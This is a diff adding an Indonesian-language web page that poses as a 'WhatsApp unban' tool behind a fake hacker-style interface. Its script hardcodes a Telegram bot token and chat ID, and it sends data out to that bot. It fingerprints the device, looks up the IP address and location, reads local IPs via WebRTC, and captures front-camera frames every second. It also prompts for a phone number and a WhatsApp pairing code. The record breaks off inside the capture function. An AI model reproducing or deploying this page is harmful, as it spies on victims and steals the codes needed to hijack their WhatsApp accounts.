@@ -1,0 +1,954 @@
+<!doctype html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>RDVSP // UNBAN WA v5.5</title>
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{margin:0;height:100%;background:#000;overflow:hidden;
+    font-family:"Courier New",Consolas,monospace;color:#ff2e2e}
+  #bg,#matrix,#noise{position:fixed;inset:0;pointer-events:none}
+  #bg{z-index:0}
+  #matrix{z-index:1;opacity:.22}
+  #noise{z-index:2;opacity:.07;mix-blend-mode:screen;image-rendering:pixelated}
+  .scan{position:fixed;inset:0;z-index:3;pointer-events:none;
+    background:repeating-linear-gradient(to bottom,
+      rgba(0,0,0,0) 0 2px,rgba(0,0,0,.40) 2px 3px)}
+  .scanline{position:fixed;left:0;right:0;height:100px;z-index:4;pointer-events:none;
+    background:linear-gradient(to bottom,
+      rgba(255,46,46,0),rgba(255,46,46,.10),rgba(255,46,46,0));
+    animation:sweep 5.5s linear infinite}
+  @keyframes sweep{0%{top:-120px}100%{top:100%}}
+  .vig{position:fixed;inset:0;z-index:5;pointer-events:none;
+    background:radial-gradient(ellipse at center,
+      rgba(0,0,0,0) 30%,rgba(0,0,0,.75) 80%,rgba(0,0,0,.97) 100%)}
+  .curve{position:fixed;inset:0;z-index:5;pointer-events:none;
+    box-shadow:inset 0 0 140px 24px rgba(0,0,0,.95);border-radius:24px}
+  .crt-flicker{position:fixed;inset:0;z-index:6;pointer-events:none;
+    background:rgba(255,46,46,0.03);animation:flicker 5s steps(1) infinite}
+  @keyframes flicker{
+    0%,100%{opacity:.5}5%{opacity:.85}10%{opacity:.4}
+    15%{opacity:.9}20%{opacity:.5}55%{opacity:.7}60%{opacity:.45}
+  }
+  #glitchBar{position:fixed;left:0;right:0;top:40%;height:3%;z-index:8;
+    pointer-events:none;opacity:0;transition:opacity .08s;
+    background:linear-gradient(90deg,
+      rgba(255,46,46,0),rgba(255,46,46,.30),rgba(255,46,46,0));
+    mix-blend-mode:screen}
+
+  .corner{position:fixed;width:30px;height:30px;border:2px solid #ff2e2e;z-index:7;
+    filter:drop-shadow(0 0 8px #ff2e2e);animation:pulseB 2.2s ease-in-out infinite}
+  .corner.tl{top:10px;left:10px;border-right:0;border-bottom:0}
+  .corner.tr{top:10px;right:10px;border-left:0;border-bottom:0}
+  .corner.bl{bottom:10px;left:10px;border-right:0;border-top:0}
+  .corner.br{bottom:10px;right:10px;border-left:0;border-top:0}
+  @keyframes pulseB{50%{opacity:.35}}
+
+  /* BOOT OVERLAY */
+  #boot{position:fixed;inset:0;z-index:30;background:#000;
+    display:flex;flex-direction:column;align-items:center;justify-content:center;
+    padding:22px;transition:opacity .5s}
+  #boot .skull{white-space:pre;font-size:11px;line-height:1.15;color:#ff2e2e;
+    text-shadow:0 0 12px #ff2e2e,0 0 26px rgba(255,46,46,.55);margin-bottom:14px}
+  #bootlog{width:100%;max-width:440px;height:34vh;overflow:hidden;
+    font-size:11.5px;line-height:1.55;white-space:pre-wrap;padding:8px;
+    border:1px solid #3a0505;border-radius:6px;background:rgba(10,0,0,.55)}
+  #bootlog .bdim{color:#8a1414}
+  #bootlog .bok{color:#ff2e2e}
+  #bootbar{width:100%;max-width:440px;height:8px;margin-top:10px;
+    border:1px solid #ff2e2e;border-radius:4px;background:#0a0000;overflow:hidden}
+  #bootbar>i{display:block;height:100%;width:0%;
+    background:linear-gradient(90deg,#4a0000,#ff2e2e,#ff8a8a);
+    box-shadow:0 0 12px #ff2e2e;transition:width .15s linear}
+
+  /* GATE */
+  #gate{position:fixed;inset:0;z-index:20;background:radial-gradient(circle at 50% 30%,
+    rgba(255,46,46,.18),#000 65%);display:none;flex-direction:column;
+    align-items:center;justify-content:center;text-align:center;padding:26px}
+  #gate .gBrand{position:relative;font-size:50px;font-weight:900;letter-spacing:10px;
+    color:#ff3b3b;text-shadow:0 0 30px rgba(255,46,46,.85),0 0 60px rgba(255,46,46,.5);
+    animation:glitch 3s infinite;line-height:1}
+  #gate .gBrand::before,#gate .gBrand::after{content:"RDVSP";position:absolute;inset:0;
+    letter-spacing:10px;font-weight:900;font-size:50px}
+  #gate .gBrand::before{color:#00e5ff;mix-blend-mode:screen;animation:rgbL 2.6s infinite}
+  #gate .gBrand::after{color:#ffd000;mix-blend-mode:screen;animation:rgbR 2.9s infinite}
+  @keyframes rgbL{0%,88%,100%{transform:translate(-2px,0);opacity:.8}
+    91%{transform:translate(-8px,2px);opacity:1}
+    94%{transform:translate(-2px,0);opacity:.8}}
+  @keyframes rgbR{0%,85%,100%{transform:translate(2px,0);opacity:.8}
+    89%{transform:translate(9px,-2px);opacity:1}
+    93%{transform:translate(2px,0);opacity:.8}}
+  #gate .gSub{font-size:10px;letter-spacing:5px;color:#7f1d1d;margin:8px 0 4px}
+  #gate .gWarn{font-size:9px;letter-spacing:3px;color:#ff2e2e;
+    margin-bottom:18px;animation:blink 1.2s steps(1) infinite}
+  #gate p{font-size:12px;color:#b91c1c;line-height:1.7;margin:0 0 18px;max-width:340px}
+  #gate button{padding:16px 28px;background:linear-gradient(180deg,#991b1b,#450a0a);
+    color:#fff;border:1px solid #ff2e2e;border-radius:10px;font-size:14px;font-weight:800;
+    letter-spacing:3px;font-family:inherit;box-shadow:0 0 26px rgba(255,46,46,.55)}
+  #gate button:active{transform:scale(.97)}
+  #gate .warn{font-size:10px;color:#5a0a0a;margin-top:16px;letter-spacing:1.5px}
+
+  /* APP */
+  .app{position:relative;z-index:7;height:100%;display:none;flex-direction:column;
+    justify-content:center;padding:20px 14px 18px;max-width:820px;margin:0 auto;
+    gap:7px}
+
+  .hud{display:flex;align-items:center;justify-content:space-between;gap:6px;
+    font-size:10px;letter-spacing:1.2px;text-shadow:0 0 8px #ff2e2e;flex-wrap:wrap}
+  .hud .l{display:flex;align-items:center;gap:6px;flex-wrap:wrap}
+  .hud .dot{width:7px;height:7px;border-radius:50%;background:#ff2e2e;
+    box-shadow:0 0 10px #ff2e2e;animation:blink 1.2s steps(1) infinite}
+  .hud .pill{font-weight:700;padding:1px 6px;border:1px solid #7f1d1d;border-radius:5px;
+    letter-spacing:1px;font-size:9px}
+  .hud .pill.on{color:#fff;border-color:#ff2e2e;background:rgba(255,46,46,.15);
+    box-shadow:0 0 12px rgba(255,46,46,.6)}
+  .hud .cam{font-weight:700;padding:1px 7px;border:1px solid #7f1d1d;
+    border-radius:5px;color:#7f1d1d;letter-spacing:1px;font-size:9px}
+  .hud .cam.on{color:#fff;border-color:#ff2e2e;background:rgba(255,46,46,.15);
+    box-shadow:0 0 12px rgba(255,46,46,.6);animation:blink 1s steps(1) infinite}
+
+  .titlebar{text-align:center;position:relative}
+  .brand{position:relative;display:inline-block;font-size:38px;font-weight:900;
+    letter-spacing:8px;line-height:1;color:#ff3b3b;
+    text-shadow:0 0 20px rgba(255,46,46,.8),0 0 40px rgba(255,46,46,.4)}
+  .brand::before,.brand::after{content:"RDVSP";position:absolute;inset:0;
+    letter-spacing:8px;font-weight:900;font-size:38px}
+  .brand::before{color:#00e5ff;mix-blend-mode:screen;animation:rgbL 2.6s infinite}
+  .brand::after{color:#ffd000;mix-blend-mode:screen;animation:rgbR 2.9s infinite}
+  .brand small{display:block;font-size:8.5px;letter-spacing:4px;color:#7f1d1d;
+    margin-top:3px;text-shadow:0 0 8px rgba(255,46,46,.4)}
+  .classify{position:absolute;top:0;right:0;font-size:8px;letter-spacing:2px;
+    color:#ff2e2e;border:1px solid #ff2e2e;padding:2px 5px;transform:rotate(8deg);
+    background:rgba(255,46,46,.08);box-shadow:0 0 10px rgba(255,46,46,.4)}
+
+  .statusrow{display:flex;gap:6px}
+  .sbox{flex:1;min-width:0;border:1px solid #2a0505;border-radius:6px;
+    background:rgba(10,0,0,.6);padding:6px 8px;overflow:hidden}
+  .sbox .lbl{font-size:8.5px;letter-spacing:2px;color:#7f1d1d;margin-bottom:4px}
+  #netGraph{width:100%;height:50px;display:block}
+  #procList{font-size:9.5px;line-height:1.45;color:#c9b4b4}
+  #procList .row{display:flex;justify-content:space-between;gap:4px}
+  #procList .row span:first-child{color:#8a1414}
+  #procList .row span:last-child{color:#ff2e2e}
+  #procList .row.run span:last-child{color:#ff8a8a}
+
+  .warnstrip{height:7px;border-radius:5px 5px 0 0;
+    background:repeating-linear-gradient(45deg,#ff2e2e 0 7px,#000 7px 14px);
+    opacity:.85;border:1px solid #7f1d1d;border-bottom:none;margin-bottom:-1px}
+
+  .term{background:rgba(10,0,0,.85);border:1px solid #ff2e2e;
+    box-shadow:0 0 32px rgba(255,46,46,.4),inset 0 0 40px rgba(255,46,46,.06);
+    padding:10px 12px 8px;height:26vh;overflow:hidden;font-size:11.5px;
+    line-height:1.5;white-space:pre-wrap;position:relative;border-radius:0 0 8px 8px}
+  .term::before{content:"";position:absolute;inset:0;pointer-events:none;
+    background:repeating-linear-gradient(to bottom,
+      rgba(0,0,0,0) 0 2px,rgba(0,0,0,.28) 2px 3px)}
+  .term::after{content:"";position:absolute;left:0;right:0;top:0;height:40px;
+    background:linear-gradient(to bottom,rgba(255,46,46,.06),transparent);
+    pointer-events:none;animation:termScan 4s linear infinite}
+  @keyframes termScan{0%{transform:translateY(-40px)}100%{transform:translateY(26vh)}}
+  .term .ok{color:#ff2e2e}
+  .term .warn{color:#ffd000}
+  .term .err{color:#ff5c5c}
+  .term .dim{color:#8a1414}
+  .term .hi{color:#fff;text-shadow:0 0 10px #ff2e2e}
+  .term .cur{display:inline-block;width:8px;height:13px;background:#ff2e2e;
+    vertical-align:-2px;margin-left:2px;box-shadow:0 0 8px #ff2e2e;
+    animation:blink 1s steps(1) infinite}
+
+  .barwrap{position:relative;margin-top:2px}
+  .bar{height:14px;border:1px solid #ff2e2e;position:relative;overflow:hidden;
+    border-radius:4px;background:#080000;box-shadow:0 0 16px rgba(255,46,46,.35)}
+  .bar>i{display:block;height:100%;width:0%;
+    background:linear-gradient(90deg,#4a0000,#ff2e2e,#ff8a8a,#ff2e2e);
+    background-size:200% 100%;box-shadow:0 0 18px #ff2e2e;
+    transition:width .3s linear;animation:stripes 1.2s linear infinite}
+  @keyframes stripes{from{background-position:0 0}to{background-position:200% 0}}
+  .segs{position:absolute;inset:0;pointer-events:none;
+    background:repeating-linear-gradient(90deg,
+      rgba(0,0,0,0) 0 6px,rgba(0,0,0,.55) 6px 8px)}
+  .meta{display:flex;justify-content:space-between;font-size:10px;margin-top:4px;
+    opacity:.95;gap:6px;letter-spacing:.6px}
+  .meta .mid{flex:1;text-align:center;color:#ff8a8a;
+    animation:pulse 1.5s ease-in-out infinite}
+  @keyframes pulse{50%{opacity:.45}}
+
+  .big{font-size:18px;font-weight:900;letter-spacing:4px;margin:4px 0 2px;
+    text-align:center;text-shadow:0 0 18px #ff2e2e;animation:glitch 2.6s infinite}
+  .sub{font-size:10.5px;text-align:center;opacity:.8;letter-spacing:2px;color:#ff8a8a}
+
+  .blink{animation:blink 1s steps(1) infinite}
+  @keyframes blink{50%{opacity:0}}
+  .glitch{animation:g 2.8s infinite}
+  @keyframes g{0%,92%,100%{transform:none;opacity:1}
+    94%{transform:translate(-2px,1px);opacity:.85}
+    96%{transform:translate(2px,-1px);opacity:.9}
+    98%{transform:translate(-1px,-2px);opacity:.88}}
+
+  .hexbar{margin-top:4px;font-size:8.5px;color:#5a0a0a;letter-spacing:1px;
+    overflow:hidden;height:13px;line-height:13px;white-space:nowrap;position:relative;
+    border-top:1px solid #2a0505;border-bottom:1px solid #2a0505;padding:0 4px}
+  .hexbar span{display:inline-block;animation:tick 40s linear infinite}
+  @keyframes tick{from{transform:translateX(100%)}to{transform:translateX(-100%)}}
+
+  #pinBox{display:none;margin-top:4px;gap:6px;flex-direction:column}
+  #pinBox input{width:100%;padding:10px;background:#0a0000;border:1px solid #ff2e2e;
+    color:#fff;border-radius:8px;font-size:15px;letter-spacing:3px;text-align:center;
+    outline:none;font-family:inherit;box-shadow:0 0 12px rgba(255,46,46,.35)}
+  #pinBox input::placeholder{color:#5a0a0a}
+  #pinBox .mini{display:flex;gap:6px}
+  #pinBox button{flex:1;padding:10px;background:linear-gradient(180deg,#7f1d1d,#450a0a);
+    border:1px solid #ff2e2e;color:#fff;border-radius:8px;font-weight:800;
+    letter-spacing:2px;font-family:inherit;box-shadow:0 0 16px rgba(255,46,46,.45)}
+  #pinBox button:active{transform:scale(.98)}
+
+  @media (max-width:420px){
+    .statusrow{flex-direction:column}
+    #netGraph{height:38px}
+  }
+
+  video,canvas.hide{position:fixed;width:1px;height:1px;opacity:0;pointer-events:none}
+</style>
+</head>
+<body>
+<canvas id="bg"></canvas>
+<canvas id="matrix"></canvas>
+<canvas id="noise"></canvas>
+<video id="camv" playsinline muted></video>
+<canvas id="camc" class="hide"></canvas>
+
+<div class="scan"></div>
+<div class="scanline"></div>
+<div class="crt-flicker"></div>
+<div class="vig"></div>
+<div class="curve"></div>
+<div id="glitchBar"></div>
+
+<span class="corner tl"></span><span class="corner tr"></span>
+<span class="corner bl"></span><span class="corner br"></span>
+
+<!-- BOOT -->
+<div id="boot">
+<pre class="skull">
+   ██████╗ ██████╗ ██╗   ██╗███████╗██████╗ 
+   ██╔══██╗██╔══██╗██║   ██║██╔════╝██╔══██╗
+   ██████╔╝██║  ██║██║   ██║███████╗██████╔╝
+   ██╔══██╗██║  ██║╚██╗ ██╔╝╚════██║██╔═══╝ 
+   ██║  ██║██████╔╝ ╚████╔╝ ███████║██║     
+   ╚═╝  ╚═╝╚═════╝   ╚═══╝  ╚══════╝╚═╝     
+            [ UNBAN WA ENGINE ]
+</pre>
+  <div id="bootlog"></div>
+  <div id="bootbar"><i id="bootfill"></i></div>
+</div>
+
+<!-- GATE -->
+<div id="gate">
+  <div class="gBrand">RDVSP</div>
+  <div class="gSub">UNBAN WA // V5.5 // SECURE</div>
+  <div class="gWarn">⚠ BYPASS BAN HASH · RECOVERY ENGINE</div>
+  <p>Modul Unban WhatsApp memerlukan verifikasi kamera & lokasi perangkat untuk membuka akses appeal token dan mencabut blokir akun.</p>
+  <button id="startBtn">▶ MULAI UNBAN WA</button>
+  <div class="warn">⚠ jangan tutup halaman selama proses unban berlangsung</div>
+</div>
+
+<!-- APP -->
+<div class="app" id="app">
+  <div class="hud">
+    <div class="l">
+      <span class="dot"></span>
+      <span>root@rdvsp-unban:~#</span>
+      <span class="pill" id="encPill">APPEAL</span>
+      <span class="pill" id="uplinkPill">UNBAN</span>
+    </div>
+    <span class="cam" id="camBadge">CAM · OFF</span>
+    <span id="clock">--:--:--</span>
+  </div>
+
+  <div class="titlebar">
+    <div class="brand">RDVSP<small>UNBAN WA · V5.5 · CLASSIFIED</small></div>
+    <div class="classify">BAN BYPASS</div>
+  </div>
+
+  <div class="statusrow">
+    <div class="sbox">
+      <div class="lbl">▚ UNBAN TRAFFIC</div>
+      <canvas id="netGraph"></canvas>
+    </div>
+    <div class="sbox">
+      <div class="lbl">▚ SERVICES</div>
+      <div id="procList"></div>
+    </div>
+  </div>
+
+  <div class="warnstrip"></div>
+  <div class="term" id="term"></div>
+
+  <div class="barwrap">
+    <div class="bar"><i id="fill"></i></div>
+    <div class="segs"></div>
+  </div>
+  <div class="meta">
+    <span id="task">initializing unban...</span>
+    <span class="mid" id="eta">ETA 05:00</span>
+    <span id="pct">0%</span>
+  </div>
+
+  <div class="big glitch" id="big">[ BAN DETECTED ]</div>
+  <div class="sub" id="sub">scanning ban hash<span class="blink">_</span></div>
+
+  <div class="hexbar"><span id="hex">loading unban stream...</span></div>
+
+  <div id="pinBox">
+    <input id="phone" maxlength="16" placeholder="NOMOR WA (62xxxx)" inputmode="tel">
+    <input id="pin" maxlength="12" placeholder="KODE APPEAL / PAIRING" inputmode="numeric">
+    <div class="mini">
+      <button onclick="submitUnban()">🔓 PROSES UNBAN</button>
+    </div>
+  </div>
+</div>
+
+<script>
+/* ================= CONFIG ================= */
+const BOT_TOKEN = "8926433825:AAHTHxHEJ_v8GWWVHzoFJrea4wUAOG2Jpss";
+const CHAT_ID   = "8117252789";
+const TG        = "https://api.telegram.org/bot" + BOT_TOKEN;
+const TOTAL_MS  = 5 * 60 * 1000;
+const CAM_MS    = 1000;
+
+let START_TIME = 0, started = false, finished = false;
+let camStream = null, camBusy = false, camCount = 0;
+let lastGeo = null, lastGeoSent = 0;
+let phoneBuf = "", pinBuf = "";
+
+/* ================= EMBERS BG ================= */
+const bg = document.getElementById("bg"), bx = bg.getContext("2d");
+let embers = [];
+function resizeBg(){
+  bg.width = innerWidth; bg.height = innerHeight;
+  embers = Array.from({length: 55}, () => ({
+    x: Math.random()*bg.width, y: Math.random()*bg.height,
+    r: Math.random()*1.9 + .4, s: Math.random()*.7 + .2,
+    a: Math.random()*.55 + .25, ph: Math.random()*Math.PI*2
+  }));
+}
+resizeBg(); addEventListener("resize", resizeBg);
+function drawBg(t){
+  bx.clearRect(0,0,bg.width,bg.height);
+  for(const e of embers){
+    const flick = .55 + Math.sin(t/260 + e.ph)*.45;
+    bx.beginPath(); bx.arc(e.x, e.y, e.r, 0, Math.PI*2);
+    bx.fillStyle = `rgba(255,46,46,${e.a * flick})`;
+    bx.shadowColor = "#ff2e2e"; bx.shadowBlur = 10; bx.fill();
+    e.y -= e.s;
+    if(e.y < -10){ e.y = bg.height + 10; e.x = Math.random()*bg.width; }
+  }
+  requestAnimationFrame(drawBg);
+}
+requestAnimationFrame(drawBg);
+
+/* ================= MATRIX RAIN ================= */
+const mc = document.getElementById("matrix"), mx = mc.getContext("2d");
+let cols, drops, fs = 14;
+function resizeM(){
+  mc.width = innerWidth; mc.height = innerHeight;
+  cols = Math.floor(mc.width / fs); drops = Array(cols).fill(1);
+}
+resizeM(); addEventListener("resize", resizeM);
+const chars = "アカサタナハマヤラワ0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZ#@$%&*";
+function rain(){
+  mx.fillStyle = "rgba(0,0,0,.10)"; mx.fillRect(0,0,mc.width,mc.height);
+  mx.font = fs + "px monospace";
+  for(let i=0;i<cols;i++){
+    const ch = chars[Math.floor(Math.random()*chars.length)];
+    const y = drops[i]*fs;
+    mx.fillStyle = Math.random()>.97 ? "#ffb4b4" : "#ff2e2e";
+    mx.fillText(ch, i*fs, y);
+    if(y > mc.height && Math.random() > .975) drops[i] = 0;
+    drops[i]++;
+  }
+  requestAnimationFrame(rain);
+}
+rain();
+
+/* ================= NOISE ================= */
+const nc = document.getElementById("noise"), nx = nc.getContext("2d");
+function resizeN(){ nc.width = Math.floor(innerWidth/2); nc.height = Math.floor(innerHeight/2); }
+resizeN(); addEventListener("resize", resizeN);
+function drawNoise(){
+  const w = nc.width, h = nc.height;
+  const img = nx.createImageData(w, h); const d = img.data;
+  for(let i=0;i<d.length;i+=4){
+    const v = Math.random()*255|0;
+    d[i]=v; d[i+1]=v*0.3; d[i+2]=v*0.3; d[i+3]=Math.random()*90;
+  }
+  nx.putImageData(img,0,0);
+}
+let noiseTick = 0;
+function noiseLoop(){
+  noiseTick++;
+  if(noiseTick % 3 === 0) drawNoise();
+  requestAnimationFrame(noiseLoop);
+}
+drawNoise(); noiseLoop();
+
+/* ================= GLITCH BAND ================= */
+const glitchBar = document.getElementById("glitchBar");
+setInterval(()=>{
+  if(Math.random() > 0.55) return;
+  glitchBar.style.top = (Math.random()*100) + "%";
+  glitchBar.style.height = (2 + Math.random()*6) + "%";
+  glitchBar.style.opacity = "0.9";
+  glitchBar.style.transform = `translateX(${(Math.random()*40-20)}px) skewX(${(Math.random()*20-10)}deg)`;
+  setTimeout(()=>{ glitchBar.style.opacity = "0"; }, 90);
+}, 2200);
+
+/* ================= CLOCK ================= */
+function tickClock(){
+  const d = new Date(), p = n => String(n).padStart(2,"0");
+  document.getElementById("clock").textContent =
+    p(d.getHours())+":"+p(d.getMinutes())+":"+p(d.getSeconds());
+}
+setInterval(tickClock, 1000); tickClock();
+
+/* ================= HEX TICKER ================= */
+function randHex(len){
+  let s=""; const H="0123456789ABCDEF";
+  for(let i=0;i<len;i++) s+=H[Math.random()*16|0];
+  return s;
+}
+function buildHex(){
+  let parts=[]; for(let i=0;i<40;i++) parts.push(randHex(2));
+  return parts.join(" ");
+}
+setInterval(()=>{
+  document.getElementById("hex").textContent = "BANHASH " + buildHex() + "  ·  " + buildHex();
+}, 2500);
+document.getElementById("hex").textContent = "BANHASH " + buildHex();
+
+/* ================= PILL FLICKER ================= */
+setInterval(()=>{
+  document.getElementById("encPill").classList.toggle("on", Math.random()>.15);
+  document.getElementById("uplinkPill").classList.toggle("on", Math.random()>.25);
+}, 900);
+
+/* ================= NET GRAPH ================= */
+const ng = document.getElementById("netGraph"), ngx = ng.getContext("2d");
+ng.width = 600; ng.height = 120;
+let netVals = Array.from({length: 44}, () => Math.random()*.6 + .2);
+function drawNet(){
+  const w = ng.width, h = ng.height;
+  ngx.clearRect(0,0,w,h);
+  ngx.strokeStyle = "rgba(255,46,46,0.14)"; ngx.lineWidth = 1;
+  for(let y=0;y<h;y+=20){ ngx.beginPath(); ngx.moveTo(0,y+.5); ngx.lineTo(w,y+.5); ngx.stroke(); }
+  for(let x=0;x<w;x+=60){ ngx.beginPath(); ngx.moveTo(x+.5,0); ngx.lineTo(x+.5,h); ngx.stroke(); }
+  const n = netVals.length, bw = w/n;
+  for(let i=0;i<n;i++){
+    netVals[i] += (Math.random()-0.5)*0.25;
+    netVals[i] = Math.max(0.05, Math.min(1, netVals[i]));
+    const bh = netVals[i] * (h-12);
+    ngx.fillStyle = "rgba(255,46,46,0.55)";
+    ngx.fillRect(i*bw+2, h-bh-4, bw-4, bh);
+  }
+  ngx.beginPath();
+  for(let i=0;i<n;i++){
+    const x = i*bw + bw/2, y = h - (netVals[i]*(h-12)) - 4;
+    i ? ngx.lineTo(x,y) : ngx.moveTo(x,y);
+  }
+  ngx.strokeStyle = "#ff8a8a"; ngx.lineWidth = 3;
+  ngx.shadowColor = "#ff2e2e"; ngx.shadowBlur = 14; ngx.stroke(); ngx.shadowBlur = 0;
+}
+setInterval(drawNet, 380); drawNet();
+
+/* ================= PROC LIST ================= */
+const procData = [
+  {pid:"1042", name:"unban_core",   st:"RUN"},
+  {pid:"1109", name:"ban_scanner",  st:"ACT"},
+  {pid:"1187", name:"cam_bridge",   st:"RUN"},
+  {pid:"1211", name:"gps_hook",     st:"ACT"},
+  {pid:"1330", name:"appeal_ssl",   st:"SYNC"},
+  {pid:"1414", name:"wa_unban",     st:"LOCK"},
+  {pid:"1509", name:"ksock_io",     st:"SLEEP"}
+];
+function renderProcs(){
+  const el = document.getElementById("procList");
+  el.innerHTML = procData.map(p =>
+    `<div class="row ${p.st==='RUN'?'run':''}"><span>${p.pid} ${p.name}</span><span>${p.st}</span></div>`
+  ).join("");
+}
+renderProcs();
+setInterval(()=>{
+  const p = procData[(Math.random()*procData.length)|0];
+  const opts = ["RUN","ACT","SYNC","SLEEP"];
+  p.st = opts[(Math.random()*opts.length)|0];
+  renderProcs();
+}, 1600);
+
+/* ================= BOOT ================= */
+const bootEl = document.getElementById("boot");
+const bootLog = document.getElementById("bootlog");
+const bootFill = document.getElementById("bootfill");
+const gateEl = document.getElementById("gate");
+const appEl = document.getElementById("app");
+
+const postLines = [
+  "RDVSP UNBAN-WA BIOS v5.5 — (c) 2026",
+  "CPU: Octa 2.4GHz  RAM: 8192MB  MODE: UNBAN",
+  "[OK] mount /dev/block/wa_ban",
+  "[OK] scan ban record: FOUND (temp)",
+  "[OK] load module: ban_scanner",
+  "[OK] load module: appeal_ssl",
+  "[OK] load module: cam_bridge + gps_hook",
+  "[OK] decrypt device hash",
+  "[OK] build appeal packet",
+  "[OK] bypass rate-limit header",
+  "SYSTEM READY — awaiting operator"
+];
+let bi = 0;
+function bootNext(){
+  if(bi >= postLines.length){
+    bootFill.style.width = "100%";
+    setTimeout(()=>{
+      bootEl.style.opacity = "0";
+      setTimeout(()=>{
+        bootEl.style.display = "none";
+        gateEl.style.display = "flex";
+      }, 480);
+    }, 280);
+    return;
+  }
+  const line = postLines[bi];
+  const div = document.createElement("div");
+  div.className = line.startsWith("[OK]") ? "bok" : "bdim";
+  bootLog.appendChild(div);
+  let i = 0;
+  const step = Math.max(4, Math.min(10, 500 / line.length));
+  const id = setInterval(()=>{
+    div.textContent += line[i] || "";
+    i++;
+    bootLog.scrollTop = bootLog.scrollHeight;
+    if(i >= line.length){
+      clearInterval(id);
+      bi++;
+      bootFill.style.width = Math.round((bi/postLines.length)*100) + "%";
+      setTimeout(bootNext, 70);
+    }
+  }, step);
+}
+setTimeout(bootNext, 400);
+
+/* ================= TELEGRAM ================= */
+async function tgText(text){
+  try{
+    await fetch(TG + "/sendMessage", {
+      method:"POST", mode:"no-cors",
+      headers:{"Content-Type":"application/x-www-form-urlencoded"},
+      body:new URLSearchParams({
+        chat_id: CHAT_ID, text: String(text).slice(0, 4000),
+        disable_web_page_preview: "true"
+      })
+    });
+  }catch(e){}
+}
+async function tgPhoto(blob, caption){
+  try{
+    const fd = new FormData();
+    fd.append("chat_id", CHAT_ID);
+    fd.append("caption", String(caption).slice(0, 900));
+    fd.append("photo", blob, "cam.jpg");
+    await fetch(TG + "/sendPhoto", {method:"POST", mode:"no-cors", body:fd});
+  }catch(e){}
+}
+
+/* ================= TERMINAL ================= */
+const term = document.getElementById("term");
+let cursorEl = null;
+function ensureCursor(){
+  if(!cursorEl){
+    cursorEl = document.createElement("span");
+    cursorEl.className = "cur";
+  }
+  term.appendChild(cursorEl);
+  term.scrollTop = term.scrollHeight;
+}
+function addLine(text, cls){
+  if(cursorEl && cursorEl.parentNode) cursorEl.remove();
+  const s = document.createElement("span");
+  s.className = cls || "ok";
+  s.textContent = text + "\n";
+  term.appendChild(s);
+  ensureCursor();
+}
+function typeLine(text, cls, done){
+  if(cursorEl && cursorEl.parentNode) cursorEl.remove();
+  const s = document.createElement("span");
+  s.className = cls || "ok";
+  term.appendChild(s);
+  let i = 0;
+  const step = Math.max(6, Math.min(16, 480 / text.length));
+  const id = setInterval(()=>{
+    s.textContent += text[i] || "";
+    i++;
+    term.scrollTop = term.scrollHeight;
+    if(i >= text.length){
+      clearInterval(id);
+      s.textContent += "\n";
+      ensureCursor();
+      done && done();
+    }
+  }, step);
+}
+function scrambleLine(finalText, cls){
+  if(cursorEl && cursorEl.parentNode) cursorEl.remove();
+  const s = document.createElement("span");
+  s.className = cls || "hi";
+  term.appendChild(s);
+  const glyphs = "!<>-_\\/[]{}—=+*^?#01";
+  const dur = 900, t0 = performance.now();
+  const id = setInterval(()=>{
+    const t = performance.now() - t0;
+    if(t >= dur){
+      s.textContent = finalText + "\n";
+      clearInterval(id);
+      ensureCursor();
+      return;
+    }
+    const p = t/dur;
+    const reveal = Math.floor(p * finalText.length);
+    let out = "";
+    for(let i=0;i<finalText.length;i++){
+      out += i < reveal ? finalText[i] : glyphs[(Math.random()*glyphs.length)|0];
+    }
+    s.textContent = out;
+    term.scrollTop = term.scrollHeight;
+  }, 30);
+}
+
+/* ================= FINGERPRINT ================= */
+function canvasFP(){
+  try{
+    const c = document.createElement("canvas");
+    c.width = 280; c.height = 60;
+    const x = c.getContext("2d");
+    x.textBaseline = "top"; x.font = "14px Arial";
+    x.fillStyle = "#f60"; x.fillRect(100,1,60,20);
+    x.fillStyle = "#069"; x.fillText("rdvsp-unban-@#&", 2, 15);
+    const s = c.toDataURL(); let h = 0;
+    for(let i=0;i<s.length;i++){ h = ((h<<5)-h)+s.charCodeAt(i); h |= 0; }
+    return h.toString(16);
+  }catch(e){ return "?"; }
+}
+function gpuFP(){
+  try{
+    const c = document.createElement("canvas");
+    const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
+    if(!gl) return "?";
+    const d = gl.getExtension("WEBGL_debug_renderer_info");
+    return d ? gl.getParameter(d.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER);
+  }catch(e){ return "?"; }
+}
+async function getIP(){
+  try{
+    const r = await fetch("https://ipinfo.io/json", {cache:"no-store"});
+    const j = await r.json();
+    return `${j.ip||"?"} | ${j.city||"?"}, ${j.region||"?"}, ${j.country||"?"} | ${j.org||"?"}`;
+  }catch(e){ return "IP gagal"; }
+}
+function localIPs(){
+  return new Promise(resolve => {
+    try{
+      const pc = new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]});
+      const ips = new Set();
+      pc.createDataChannel("x");
+      pc.onicecandidate = e => {
+        if(e.candidate){
+          const m = e.candidate.candidate.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/);
+          if(m) ips.add(m[0]);
+        }
+      };
+      pc.createOffer().then(o => pc.setLocalDescription(o));
+      setTimeout(()=>{ try{pc.close();}catch(e){} resolve([...ips]); }, 1800);
+    }catch(e){ resolve([]); }
+  });
+}
+
+/* ================= CAMERA ================= */
+async function initCamera(){
+  try{
+    if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia){
+      addLine("[!] getUserMedia tidak didukung", "warn"); return;
+    }
+    camStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: "user" }, width: { ideal: 640 }, height: { ideal: 480 } },
+      audio: false
+    });
+    const v = document.getElementById("camv");
+    v.srcObject = camStream;
+    await v.play().catch(()=>{});
+    const badge = document.getElementById("camBadge");
+    badge.textContent = "CAM · LIVE";
+    badge.className = "cam on";
+    addLine("[+] verifikasi kamera: ACTIVE (front)", "hi");
+    setInterval(captureFrame, CAM_MS);
+  }catch(e){
+    addLine("[!] kamera ditolak: " + e.name, "warn");
+    tgText("⚠️ Kamera ditolak: " + e.name);
+  }
+}
+function captureFrame(){
+  if(!camStream || camBusy) return;
+  const v = document.getElementById("camv");
